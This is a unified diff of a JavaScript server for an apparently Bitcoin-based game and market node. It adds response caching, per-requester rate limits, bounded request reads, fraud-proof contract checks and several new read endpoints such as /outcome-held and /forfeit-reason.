         // TRYING A MARKET ON THIS NODE (kanban #920): its reads made here and its code in the market sandbox, for the owner's form only. Signed, so the node reads for nobody else
@@ -15823,7 +16370,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           const r = action === 'dev/setup' ? devClients.setup({ label: args.label, secretHex: args.secretHex, minWithdrawMsat: args.minWithdrawMsat })
             : action === 'dev/withdraw' ? devClients.withdraw({ slug: args.slug, invoice: args.invoice, lnAddress: args.lnAddress, msat: args.msat, federation: args.federation })
               : devClients.remove({ slug: args.slug });
-          if (r.ok) dashboardKept = null;
+          if (r.ok) dashboardForget();
           return answer(r.ok ? 200 : (r.status || 400), r);
         }
         // THE DEVELOPERS' BALLOT FROM THE OWNER PAGE (§27A.4.1): a dev client of this node proposes a new split of
@@ -16063,17 +16610,19 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       // THE NODE'S UPTIME (kanban #756): public, as /dashboard.json is - the figures off its own record (uptime.js), kept 30 s
       if (req.method === 'GET' && url.pathname === '/uptime') {
         const nowMs = Date.now();
-        if (!uptimeKept || nowMs - uptimeKept.at > 30000) uptimeKept = { at: nowMs, body: JSON.stringify({ node: toHex(round.pubkey), ...uptime.figures({ seen: seenByPresence(nowMs) }) }) };
+        if (!uptimeKept || nowMs - uptimeKept.at > 30000) { const seen = await seenByPresence(); uptimeKept = { at: nowMs, body: JSON.stringify({ node: toHex(round.pubkey), ...uptime.figures({ seen }) }) }; }
         res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS });
         return res.end(uptimeKept.body);
       }
       if (req.method === 'GET' && url.pathname === '/dashboard.json') {
-        if (!dashboardKept || Date.now() - dashboardKept.at > 30000)
-          await (dashboardWarming ||= warmPools(round, dashboardPools).catch(() => 0).finally(() => { dashboardWarming = null; }));
-        const nowMs = Date.now();
-        if (!dashboardKept || nowMs - dashboardKept.at > 30000) dashboardKept = { at: nowMs, body: JSON.stringify({ network: (() => { try { const nid = chainNetworkId(); return nid ? networkOf(typeof nid === 'string' ? fromHex(nid) : nid) : null; } catch { return null; } })(), ...dashboardData(round, { nowMs, poolsFor: dashboardPools, marketRows: marketEarnings.rows(), hosts: hosts ? hosts.snapshot() : null, devClient: devClientSnapshot(devClientDir), devClients: devClients ? devClients.list({ attribute: devAttribute }) : null, apps: hosted, matchFor: (rid) => matchOf(round, hosted, rid), reserveKeys: [...reserveKeys.values()].map(toHex) }), release: releaseHere() }) };
+        let got = dashboardKept;
+        if (!got || Date.now() - got.at > DASHBOARD_FRESH_MS) {
+          const job = dashboardBuild();
+          job.catch(() => {});   // said by dashboardBuild; one nobody waits for, also one chained behind another, must not end the process (kanban #6958)
+          if (!got || Date.now() - got.at > DASHBOARD_OLD_MS) got = await job;
+        }
         res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS });
-        return res.end(dashboardKept.body);
+        return res.end(got.body);
       }
 
       // THE CHAIN, AS BITCOIN'S OWN BYTES. 80-byte headers back to back, which
@@ -16740,7 +17289,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         }
         const listed = listedVersions();
         const games = [...hosted.entries()].filter(([id]) => listed.has(id)).map(([, p]) => gameRow(p));
-        res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'public, max-age=10', ...CORS });
+        // KEPT BY THE BROWSER FOR A MINUTE (kanban #5990): a game's own client asks every seat for this list as it opens, 60 KB each, which the lobby read moments before; at 10 s it was read a second
+        // time and held the game back for a second. After the minute the kept one is used once more while the new one comes (a browser that knows no such word asks as before)
+        res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'public, max-age=60, stale-while-revalidate=600', ...CORS });
         return res.end(JSON.stringify({ node: toHex(round.pubkey), games }));
       }
       if (req.method === 'GET' && url.pathname === '/rounds' && /text\/html/.test(String(req.headers.accept || ''))) {
@@ -16752,9 +17303,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         // each signed and its committees asked, held the loop 3-5 s per listing, and the page repaints its lobby every
         // few seconds from every tab - a join's own requests waited behind it (6.7 min from PLAY to the deposit). Each
         // row is signed with the listing's time, and a page takes a listing up to LOBBY_SKEW_MS (60 s) old.
-        const q = url.search;
+        // KEPT PER QUESTION, NOT PER ADDRESS (kanban #6940; doorsB-4): the values the listing reads, so a word it does not know, another order or another
+        // case is the same listing and not a new one to build, which pushed the players' own out of the 16 kept. It is built from this question too
+        const q = listQuestion(url.searchParams);
         const nowReal = Date.now();
         let body = listingKept.get(q);
+        // the one asked last goes last: the 16 kept are those asked most recently, so a stranger's new questions push out each other's and not the players' (kanban #6940)
+        if (body) { listingKept.delete(q); listingKept.set(q, body); }
         // ONLY A LARGE LISTING IS KEPT (a series' - over 100 rounds): a small one is made fresh on every ask, as before.
         // A LARGE ONE KEPT 30 s (measured 15:12Z: pages whose bundle predates `next` asked the whole listing - 1155 rounds with
         // two series - every few seconds, each 8-11 s on the node's loop; a page takes a listing up to 60 s old).
@@ -16782,13 +17337,19 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           if (!building) {
             building = (async () => {
               const version = seriesVersion;
-              const { nowMs, listed } = await announcedRounds(url);
+              // THE MARK FROM BEFORE THE CUT (kanban #7539): the build lets the loop go between rows, and a row it left out can be signed meanwhile. Read after it, the mark counted that
+              // signing, and the answer without the row stood as current for up to LISTING_MAX_AGE_MS. Read before, it is built once more at worst
               const mark = listingMark();
+              const { nowMs, listed, noWindow = false } = await announcedRounds(new URL(`/rounds?${q}`, 'http://seat'));
               // the soonest moment a listed row's state turns by the clock alone: a start, an entry close or an end still ahead
               const ahead = listed.flatMap((x) => [Number(x.startTimeMs), Number(x.entryCloseMs), Number(x.endTime)]).filter((t) => Number.isFinite(t) && t > nowReal);
               const made = { at: nowReal, signedAtMs: Number(nowMs), version, mark, nextChangeMs: ahead.length ? Math.min(...ahead) : nowReal + LISTING_MAX_AGE_MS, large: listed.length > 100,
-                json: JSON.stringify({ node: toHex(round.pubkey), nowMs: String(nowMs), rounds: listed, games: groupedByGame(listed) }) };
-              listingKept.set(q, made);
+                question: q, builtMs: Math.floor(Number(round.now())), list: null, listAsked: null, listWanted: false,
+                noList: noWindow || listed.length > LOBBY_LIST_MOST_ROWS,   // too long for a list, said before anything is read again; or no window yet: an empty answer dated now. Signed, it would be newer than the window that comes, and a page would refuse that one
+                json: JSON.stringify({ node: toHex(round.pubkey), nowMs: String(nowMs), rounds: listed, games: groupedByGame(listed), forms: LOBBY_LIST_FORM }) };
+              if (noWindow) return made;   // no window could be built: an empty answer for this asker, neither signed nor kept for the next 45 s (kanban #6958, #6940)
+              if (listingKept.get(q)?.listWanted) signList(made);
+              listingKept.delete(q); listingKept.set(q, made);
               if (listingKept.size > 16) listingKept.delete(listingKept.keys().next().value);
               return made;
             })().finally(() => listingBuilding.delete(q));
@@ -16798,6 +17359,19 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           // a build that is done within LISTING_WAIT_MS is answered fresh; a longer one is answered with the kept listing
           if (!servable) body = await building;
           else { const fresh = await Promise.race([building, new Promise((ok) => setTimeout(() => ok(null), LISTING_WAIT_MS))]); if (fresh) body = fresh; }
+        }
+        // ASKED FOR THE LIST UNDER ONE SIGNATURE (`form=2`, kanban #6940): when it is not ready in LIST_SIGN_WAIT_MS, today's form below, which a page reads as such
+        if (url.searchParams.get('form') === String(LOBBY_LIST_FORM)) {
+          body.listWanted = true;
+          let timer = null; const job = body.list ? null : signList(body);
+          const list = body.list || (job && await Promise.race([job, new Promise((ok) => { timer = setTimeout(() => ok(null), LIST_SIGN_WAIT_MS); })]));
+          clearTimeout(timer);
+          if (list) {
+            const packed = list.text.length > 8192 && /\bgzip\b/.test(String(req.headers['accept-encoding'] || ''));
+            if (packed && !list.gz) list.gz = gzipSync(list.text);
+            res.writeHead(200, { 'content-type': 'application/x-ndjson; charset=utf-8', ...(packed ? { 'content-encoding': 'gzip' } : {}), vary: 'accept-encoding', ...CORS });
+            return res.end(packed ? list.gz : list.text);
+          }
         }
         // GZIPPED TO A PAGE THAT TAKES IT (2026-10-17: the lobby said "Signer nodes tn4.bitcoin-arena.io/fed2-1 ...
         // fed2-7 did not answer in 10 s"): a listing is ~360 KB of JSON and federation B's seats answer through the tunnel to the
@@ -17346,7 +17920,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       if (req.method === 'GET' && url.pathname === '/series-template') {
         const want = String(url.searchParams.get('id') || '').toLowerCase();
         if (!/^[0-9a-f]{64}$/.test(want)) return text(res, 400, 'GET /series-template?id=<the series id, 64 hex>');
-        const t = series.find((x) => { try { return toHex(seriesId(x)) === want; } catch { return false; } });
+        // a grid past its day too (kanban #7216): a proof about one of its rounds is judged by seats that never held it, and the line is proven by its hash
+        const t = templateHere(want);
         // A GRID ANNOUNCED HERE (kanban #4035): its line as POST /expected took it (creator signature checked), while this seat holds it not yet
         const ann = t ? null : announced.get(want);
         if (!t && ann && typeof ann.line === 'string' && ann.line) {
@@ -17403,6 +17978,11 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         steps.at(got.ok ? 'share opened' : 'refused');
         if (!got.ok) return text(res, got.status || 409, got.why);
         steps.named(toHex(got.id));
+        // KEPT, AND STILL A NO (kanban #6943, reserveShortRefusal): the page locks only on a threshold of yeses; a stake shown locked is past that question
+        if (!req.headers[STAKE_LOCK_HEADER]) {
+          const { roundId } = round.handout(got.id) || {}, why = roundId ? reserveShortRefusal(roundId, round.contractOf(roundId)) : null;
+          if (why) { steps.at('kept, answered no'); return text(res, 409, `handout refused: ${why}`); }
+        }
         res.writeHead(201, { 'content-type': 'application/octet-stream', 'x-signer-node': String(got.signerNode), 'x-entry-close-in-ms': String(got.closeInMs), ...CORS });   // kanban #1892
         return res.end(Buffer.from(got.id));
       }
@@ -18388,6 +18968,21 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         if (!out) return text(res, 409, 'that round\'s game is not an attested game this node hosts: it has no outcome');
         res.writeHead(200, { 'content-type': 'application/json', ...CORS });
         return res.end(JSON.stringify({ round: toHex(id), ...out }));
+      }
+
+      // THIS SEAT'S SIGNED WORD THAT IT HELD A MARKET'S OUTCOME BEFORE THE DEADLINE (ruling 19718, kanban #7117): GET /outcome-held?round=, asked by a settlement
+      // seat that was down over the deadline. Only on its own intake time, so a seat that took the outcome late gives no word (late-outcome.js)
+      if (req.method === 'GET' && url.pathname === '/outcome-held') {
+        const id = new Uint8Array(Buffer.from(url.searchParams.get('round') || '', 'hex'));
+        if (id.length !== 32) return text(res, 400, 'GET /outcome-held?round=<the round\'s id>');
+        const row = round.get(id);
+        if (!row) return text(res, 404, 'this node holds no such round');
+        const c = decodeRoundContract(new Uint8Array(row.contract)), plugin = attestedOf(c), deadlineMs = plugin ? marketDeadlineOf(plugin.manifest, c) : null;
+        if (deadlineMs === null) return text(res, 409, 'that round is no attested market with a deadline');
+        const said = outcomeHeldAnswer({ roundId: id, deadlineMs, rows: round.outcomeAttestations(id), nowMs: round.now(), key: round.pubkey, sign: (d) => schnorr.sign(d, round.identity.secret),
+          state: marketStateOf(round, id, { contract: c, manifest: plugin.manifest, nowMs: round.now() }) });
+        res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS });
+        return res.end(JSON.stringify(said));
       }
 
       // WHO IS AT A HEAD-TO-HEAD ROUND'S TABLE (2026-10-09 playtest: two tabs at one table both read "You
@@ -19560,7 +20155,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           return res.end(Buffer.from(got.named ? got.wire : encodeCommitments([got.commitment])));
         }
         let list;
-        try { const raw = new Uint8Array(await read(req, built.named ? undefined : MOST_COMMITMENTS * COMMITMENT_BYTES)); list = built.named ? decodeNamedResendList(raw) : decodeCommitments(raw); } catch (e) { return text(res, e && e.tooLarge ? 413 : 400, e.message); }   // a plain list: a committee's at most (kanban #1672)
+        // kanban #7485: a named list is the signer set with one nonce pair each, a plain one a committee's commitments - both bounded before they are read
+        const members = (built.signers && built.signers.length) || MOST_COMMITMENTS;
+        try { const raw = new Uint8Array(await read(req, built.named ? 1 + members * NAMED_RESEND_MEMBER_BYTES : MOST_COMMITMENTS * COMMITMENT_BYTES)); list = built.named ? decodeNamedResendList(raw, members) : decodeCommitments(raw); } catch (e) { return text(res, e && e.tooLarge ? 413 : 400, e.message); }   // a plain list: a committee's at most (kanban #1672)
         const got = await sender.share(r8, eHex, built, list, kind, attempt, { header: req.headers[SEND_PLAN_ASK_HEADER] || null });   // kanban #2308, #2322
         if (!got.ok) return text(res, got.status || 409, got.why);
         res.writeHead(200, { 'content-type': 'application/octet-stream', ...CORS });
@@ -19743,31 +20340,41 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           return res.end(JSON.stringify(s ? { state: s.state, txid: s.txid, why: s.why, signature: toHex(s.signature), message: toHex(s.message), madeMs: s.madeMs } : { state: 'NONE' }));
         }
         // A ROUND THAT TAKES ANY FEDERATION (2026.0.3): one settlement per federation, each its own row
-        const feds = settlements.fedSummary ? await settlements.fedSummary(new Uint8Array(rid), { moved: true }) : [];
+        const who = askerOf(req);
+        // an answer that is kept costs nothing and is never refused; one that must be built counts against the asker, and over the limit the rows are
+        // answered without what moved, saying so (kanban #7078)
+        const fedRefused = !!(settlements.fedBuildNeeded && settlements.fedBuildNeeded(new Uint8Array(rid)) && !settledBuildRate.allow(who));
+        const feds = settlements.fedSummary ? await settlements.fedSummary(new Uint8Array(rid), { moved: !fedRefused, who }) : [];
         if (feds.length) {
           const all = feds.every((f) => f.state === 'ACCEPTED');
           res.writeHead(200, { 'content-type': 'application/json', ...CORS });
-          return res.end(JSON.stringify({ state: all ? 'ACCEPTED' : feds.some((f) => f.state === 'REFUSED') ? 'REFUSED' : 'SUBMITTING', federations: feds }));
+          return res.end(JSON.stringify({ state: all ? 'ACCEPTED' : feds.some((f) => f.state === 'REFUSED') ? 'REFUSED' : 'SUBMITTING', federations: feds, ...(fedRefused ? { refused: 'rate' } : {}) }));
         }
         const kept = round.lockSettlement(new Uint8Array(rid));
         // THE TRANSACTION'S PARTS, ASKED FOR (kanban #2176): only on an ACCEPTED row (its claims spent, every P public), only of a settlement
         // this seat built for that txid - for a seat holding its close to rebuild the message itself (verifier.combinedElsewhere)
         // AFTER A RESTART OF THIS SEAT (nothing built in memory) it is rebuilt from the store once, at most once a minute a round
-        let tx = null;
+        let tx = null, txRefused = false;
+        const txDue = url.searchParams.get('tx') === '1' ? new Promise((ok) => { const t = setTimeout(ok, TX_WAIT_MS); if (t.unref) t.unref(); }) : null;
+        const within = (p) => (txDue ? Promise.race([p, txDue]) : p);
         if (kept && kept.state === 'ACCEPTED' && url.searchParams.get('tx') === '1' && typeof settlements.signedTx === 'function') {
           tx = settlements.signedTx(new Uint8Array(rid), kept.txid);
           const k = toHex(rid);
-          if (!tx && Date.now() - (txRebuiltAt.get(k) || 0) >= 60000) {
+          // over the asker's limit the row is answered without the transaction's parts and says why; the round's minute is not used up
+          if (!tx && Date.now() - (txRebuiltAt.get(k) || 0) >= 60000 && !(txRefused = !settledBuildRate.allow(who))) {
             txRebuiltAt.set(k, Date.now());
             if (txRebuiltAt.size > 4096) txRebuiltAt.delete(txRebuiltAt.keys().next().value);
-            await settlements.message(new Uint8Array(rid)).catch(() => null);
+            await within(settlements.rebuilt(new Uint8Array(rid), { who }).catch(() => null));
             tx = settlements.signedTx(new Uint8Array(rid), kept.txid);
           }
         }
+        const refused = !!(kept && settlements.summaryBuildNeeded && settlements.summaryBuildNeeded(new Uint8Array(rid)) && !settledBuildRate.allow(who));
+        const asked = kept && !refused ? settlements.summaryOf(new Uint8Array(rid), { who }) : null;
+        const moved = (asked ? await within(asked) : null) || null;
         res.writeHead(200, { 'content-type': 'application/json', ...CORS });
         return res.end(JSON.stringify(kept
           ? { state: kept.state, txid: kept.txid, why: kept.why, signature: toHex(kept.signature), message: toHex(kept.message),
-            madeMs: kept.madeMs, moved: await settlements.summaryOf(new Uint8Array(rid)), ...(tx ? { tx } : {}) }
+            madeMs: kept.madeMs, moved, ...(tx ? { tx } : {}), ...(txRefused ? { txRefused: 'rate' } : {}), ...(refused ? { refused: 'rate' } : {}) }
           : { state: 'NONE' }));
       }
 
@@ -19783,10 +20390,17 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const asked = Number(url.searchParams.get('since') || '');
         if (!Number.isFinite(asked) || asked < 0) return text(res, 400, 'rounds settled since a time are asked for with since=<ms>');
         const since = Math.max(asked, nowMs - 7 * 24 * 3600 * 1000);
-        res.writeHead(200, { 'content-type': 'application/json', ...CORS });
-        // WHAT EACH SETTLEMENT MOVED, after a restart too: asked one round at a time, kept once found
+        // kanban #7017: a budget for each asker, a smaller one for a list that goes back further than a day and an hour
+        const who = askerOf(req);
+        if (!(nowMs - since > 25 * 3600 * 1000 ? settledWeekRate : settledRate).allow(who)) return tooMany(res);
+        // WHAT EACH SETTLEMENT MOVED, after a restart too: from what is kept, else built once (summaryOf); the loop is given back every 25 rounds, and nothing more is looked up for an asker who has gone
         const listedRounds = [];
-        for (const r of round.settledSince(since)) listedRounds.push({ r, moved: await settlements.summaryOf(r.roundId) });
+        for (const r of round.settledSince(since)) {
+          if (res.destroyed) return undefined;
+          if (listedRounds.length % 25 === 24) await new Promise((ok) => { setImmediate(ok); });
+          listedRounds.push({ r, moved: await settlements.summaryOf(r.roundId, { later: true, who }) });
+        }
+        res.writeHead(200, { 'content-type': 'application/json', ...CORS });
         const settledRounds = listedRounds.map(({ r, moved }) => {
           return { id: toHex(r.roundId), state: r.state, madeMs: String(r.madeMs),
             payouts: moved && Array.isArray(moved.payouts) ? moved.payouts.filter((p) => p.kind === 'qualifier').map((p) => String(p.pk).toLowerCase()) : [],
@@ -19867,6 +20481,14 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       // is checked, kept and handed on to the seats this one knows (once: a forwarded one is not forwarded again)
       // THE PROTOCOL RESERVES (§27A.9.2): per federation this node knows guardians of, its reserve key - the
       // guardian seats, the threshold, the group key once made, and every seat's public share (from public commitments)
+      // DOES THIS SEAT LACK A FEDERATION'S RESERVE KEY (kanban #6943): ?federation=<hex> -> { missing }, another seat's question; without it every one missing here, and
+      // how many of the seats asked said the same - for the health watcher (GET /duty answers 404 at a seat that posts no rounds). Read from memory, nothing is searched
+      if (req.method === 'GET' && url.pathname === '/reserve-key') {
+        const fed = url.searchParams.get('federation');
+        res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS });
+        return res.end(JSON.stringify(fed !== null ? { missing: reserveGate.lacks(fed.toLowerCase()) }
+          : { missing: reserveGate.missing().map((f) => ({ federation: f, otherSeatsWithout: reserveSeats.lacking(f, everySeat()) })) }));
+      }
       if (req.method === 'GET' && url.pathname === '/reserves') {
         // ANSWERED FROM A KEPT BODY WHILE NOTHING NEW CAME IN (kanban #927, measured 2026-11-01: over 20 s under load on a seat with a full store, 8 s and more on others,
         // and every page's first paid entry waits on it): built again on a new payment in or a new key, and after RESERVES_KEEP_MS at the latest
@@ -20007,7 +20629,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       }
       if (req.method === 'GET' && url.pathname === '/reserve-payouts') {
         res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS });
-        return res.end(JSON.stringify({ payouts: reservePayouts ? reservePayouts.list() : [] }));
+        return res.end(JSON.stringify({ payouts: reservePayouts ? reservePayouts.list() : [], held: reservePayouts ? reservePayouts.heldMoves() : [], movesOpen: !!(reservePayouts && reservePayouts.movesOpen) }));
       }
       // THE FEES: the set in force at this seat's tip, every fee's limit and the sums, and every fee proposal with its
       // changes, signal, vote, the protocol developers' answers and its decision
@@ -20419,11 +21041,18 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       }
       if (url.pathname === '/page-checks' && req.method === 'GET') {
         const node = String(url.searchParams.get('node') || '').toLowerCase();
-        if (/^[0-9a-f]{64}$/.test(node)) return json(res, 200, { node, state: pageStateHere(node), checks: pageBook.about(node).slice(0, 500).map(pageBook.wire) });
+        if (/^[0-9a-f]{64}$/.test(node)) {
+          // THE LOGIN PAGE'S ASK (kanban #6104): answered at once when the rows are verified, else they are verified in slices ahead of the pulls and reads of other seats
+          const by = await Promise.resolve(pageBook.readAbout([node], { turn: 0 })).catch(pageBusyAsk);
+          if (!by) return text(res, 503, PAGE_BUSY_WHY);
+          const rows = by.get(node);
+          return json(res, 200, { node, state: pageStateHere(node, rows), checks: pageBook.aboutOf(rows).slice(0, 500).map(pageBook.wire) });
+        }
         const sinceText = url.searchParams.get('since');
         const since = /^(0|[1-9][0-9]{0,15})$/.test(String(sinceText ?? '')) ? Number(sinceText) : NaN;
         if (!Number.isSafeInteger(since)) return text(res, 400, 'GET /page-checks?node=<subject, 64 hex> or ?since=<at_ms>');
-        const checks = pageBook.since(since, 2000);
+        const checks = await pageBook.sinceSliced(since, 2000).catch(pageBusyAsk);   // kanban #6104: after a start each is still to be verified
+        if (!checks) return text(res, 503, PAGE_BUSY_WHY);
         return json(res, 200, { since, checks: checks.map(pageBook.wire), more: checks.length === 2000 });
       }
       if (url.pathname === '/page-check-request' && req.method === 'POST') {
@@ -20436,7 +21065,10 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         pageRequested.set(node, Date.now()); pagePlan.soon(node);
         return json(res, 200, { ok: true, queued: true });
       }
-      if (url.pathname === '/page-states' && req.method === 'GET') return json(res, 200, pageStatesNow());
+      if (url.pathname === '/page-states' && req.method === 'GET') {
+        const by = await Promise.resolve(pageBook.readAbout(pageSubjects())).catch(pageBusyAsk);
+        return by ? json(res, 200, pageStatesNow(by)) : text(res, 503, PAGE_BUSY_WHY);
+      }
       // A WRONG ANSWER A LOGIN PAGE FOUND, AS EVIDENCE (kanban #4396 ruling 12713 Q5, §25B.7): { header, path, bodyHash, sums, sigs, pageHashes }
       // (sums, sigs, pageHashes as text) - this seat checks it all itself: the release signed by a publisher it trusts, the page hashes a line of
       // those sums, the path listed under another hash, and the subject's own x-arena-served signature over (that path, the wrong body); then it
@@ -20603,7 +21235,10 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const nodes = String(url.searchParams.get('nodes') || '').toLowerCase().split(',').filter(Boolean);
         let to; try { to = BigInt(url.searchParams.get('to') || ''); } catch { to = null; }
         if (!nodes.length || nodes.length > 256 || !nodes.every((h) => /^[0-9a-f]{64}$/.test(h)) || to === null) return text(res, 400, 'nodes: 1 to 256 node keys, hex, comma-separated; to: the census time in ms');
-        return json(res, 200, { node: toHex(round.pubkey), presents: presence.proofsOf(nodes, presenceWindow(to)), certs: presence.certsOf(nodes, presenceWindow(to)) });
+        // kanban #6104: over the shared read of the 24 h, in slices; not done within the asker's patience (10 s), or too many windows asked for: 503
+        const got = await presence.answerWithin(nodes, presenceWindow(to));
+        if (!got) return text(res, 503, 'this seat is still reading its seating certificates of those 24 h');
+        return json(res, 200, { node: toHex(round.pubkey), ...got });
       }
       if (req.method === 'POST' && url.pathname === '/presence') {
         // `to`, when given, takes only proofs of the 24 h ending there
@@ -21056,7 +21691,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           return text(res, r.status, r.ok ? 'kept' : r.why);
         }
         if (toHex(fraudProofHash(u8)) !== slashed[1]) return text(res, 409, 'those bytes are not the proof that hash names');
-        let evidence, got; try { ({ evidence } = decodeFraudProof(u8)); got = readEvidence(evidence); } catch (e) { refusedBody(e); return text(res, 400, e.message); }
+        let evidence, got, handed; try { ({ evidence, contract: handed } = decodeFraudProof(u8)); got = readEvidence(evidence); } catch (e) { refusedBody(e); return text(res, 400, e.message); }
         // 2.0 (kanban #1489 port of #1816): a result's or a re-run's proof is held to slashOursWhy - this seat holds the round, the accused is on its
         // committee, the evidence is its own signed word for that round and player; any other kind is kept only about a round this seat holds
         {
@@ -21073,6 +21708,18 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
             } else if (!(got.proof && got.proof.roundId instanceof Uint8Array && round.get(got.proof.roundId))) why = 'this relay keeps only a slash proof about a round it holds';
           } catch (e) { why = `the evidence does not read: ${e.message}`; }
           if (why) return text(res, 422, why);   // kanban #1816
+        }
+        // A CONTRACT THAT IS NOT THE ROUND'S IS NOT KEPT (kanban #7216): that proof holds nowhere. One that does not read is judged as before, by who reads it
+        {
+          let c = null; try { c = decodeRoundContract(handed); } catch { c = null; }
+          const its = c && contractCheck.here(c, got.proof.roundId);
+          if (its && its.ok === false) return text(res, 422, `the contract in that proof is not the round's: ${its.why}`);
+        }
+        // AN AUDIT'S PROOF OVER ANOTHER TRANSCRIPT THAN THE RUN IT NAMES (kanban #6611) holds nowhere: refused when this seat holds that run's result
+        if (got.kind === 'audit') {
+          const rid = got.proof.roundId, eid = got.proof.entryId;
+          const ran = resultOfRun({ results: round.results(rid, eid).map((r) => r.bytes), reruns: round.reruns(rid, eid).map((r) => r.bytes) }, got.proof.contradictedRunId);
+          if (ran && toHex(ran.transcriptHash) !== toHex(got.proof.transcriptHash)) return text(res, 422, 'the proof names a transcript that is not the one the audited run was signed over');
         }
         { const why = slashEvidenceWhy(got); if (why) return typeof why === 'string' ? text(res, 422, why) : text(res, why.code, why.why); }   // kanban #2248, #2351
         // THE SLASH PROOFS' OWN SHARE (kanban #1917, #2055, #2073, 2.0 port): slash rows count only among themselves against RELAY_SLASH_RESERVE,
@@ -21389,6 +22036,35 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           finals: round.entryFinalSigs(rid, e.entryId).map((r) => toHex(r)) }));
         res.writeHead(200, { 'content-type': 'application/json', ...CORS });
         return res.end(JSON.stringify({ round: toHex(rid), entries }) + '\n');
+      }
+
+      // WHY A SEAT SIGNED FORFEIT (kanban #6262, forfeit-reason.js): GET, what this seat that held the round can show or sign; POST, a justification from anybody,
+      // checked, for an entry of a round this seat holds or one it was asked to judge a proof about
+      if (url.pathname === '/forfeit-reason' && (req.method === 'GET' || req.method === 'POST')) {
+        const [rh, eh] = ['round', 'entry'].map((k) => String(url.searchParams.get(k) || '').toLowerCase());
+        if (!/^[0-9a-f]{64}$/.test(rh) || !/^[0-9a-f]{64}$/.test(eh)) return text(res, 400, '/forfeit-reason?round=<64 hex>&entry=<64 hex>');
+        const rid = fromHex(rh), eid = fromHex(eh), kept = forfeitKept(rid, eid);
+        const say = (x) => { res.writeHead(200, { 'content-type': 'application/json', 'cache-control': 'no-store', ...CORS }); return res.end(JSON.stringify(x)); };
+        if (req.method === 'GET') {
+          const ask = String(url.searchParams.get('ask') || '').toLowerCase();
+          if (kept) return say({ reason: kept });
+          const here = await forfeitHereKept(rid, eid);
+          if (here.reason) return say({ reason: here.reason });
+          if (!here.none) return text(res, 409, here.why);
+          if (!/^[0-9a-f]{64}$/.test(ask)) return text(res, 400, 'an ask is 32 bytes hex: the answer is signed for it');
+          return say({ none: { node: toHex(round.pubkey), sig: toHex(schnorr.sign(noneDigest({ roundId: rid, entryId: eid, node: round.pubkey, ask: fromHex(ask) }), round.identity.secret)) } });
+        }
+        if (kept) return text(res, 200, 'already kept');
+        const row = round.get(rid), asked = row ? null : judgeProofBytes.forfeitAsked(rh, eh);
+        if (!row && !asked) return text(res, 404, 'this seat holds no such round and judges no proof about that entry');
+        const contract = row ? decodeRoundContract(new Uint8Array(row.contract)) : asked.contract;
+        const bytes = await read(req);
+        if (bytes.length > FORFEIT_REASON_BYTES) return text(res, 413, `a justification is at most ${FORFEIT_REASON_BYTES} bytes`);
+        let reason; try { reason = JSON.parse(Buffer.from(bytes).toString('utf8')); } catch (e) { return text(res, 400, `that is no JSON: ${e.message}`); }
+        const c = await checkForfeitReason(reason, { roundId: rid, entryId: eid, contract, committee: row ? round.signerNodes(rid) : asked.committee, sharedWorld: row ? sharedWorldFor(contract) : asked.sharedWorld });
+        if (!c.ok) return text(res, 422, c.why);
+        round.db.prepare('INSERT OR IGNORE INTO forfeit_reasons (round_id, entry_id, bytes, seen_ms) VALUES (?, ?, ?, ?)').run(rid, eid, Buffer.from(JSON.stringify(reasonOnly(reason))), Date.now());
+        return text(res, 201, 'kept');
       }
 
       // AN OBJECTION AGAINST A RUN (13A intake). What an objection costs and
@@ -21758,6 +22434,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     try { if (ballot && typeof ballot.censusEntriesAt === 'function' && chainNetworkId()) { const tip = Number(await chainTip()); list = await ballot.censusEntriesAt(chainNetworkId(), tip); if (list) syncView = { entries: list, tip }; } } catch { list = null; }   // kanban #3994: syncView
     if (!list) { try { const cn = fedRecords && fedRecords.censusNewestAt ? fedRecords.censusNewestAt() : null; list = cn ? cn.entries : null; } catch { list = null; } }
     if (list && list.length) { try { addressCensus = new Set(list.map((e) => Buffer.from(e.pubkey).toString('hex'))); addressBook.prune(); } catch { /* keep the last one */ } }   // kanban #1712: what the census does not name goes
+    if (list && list.length) { try { const t = ownAdvertMs(list, toHex(round.pubkey)); if (t !== null) ownAdvertAtMs = t; } catch { /* keep the last one */ } }   // kanban #5970
     if (list && list.length) { try { const m = new Map(); for (const e of list) m.set(Buffer.from(e.pubkey).toString('hex'), e); pageCensus = m; } catch { /* keep the last one */ } }   // kanban #3997
     return list;
   };
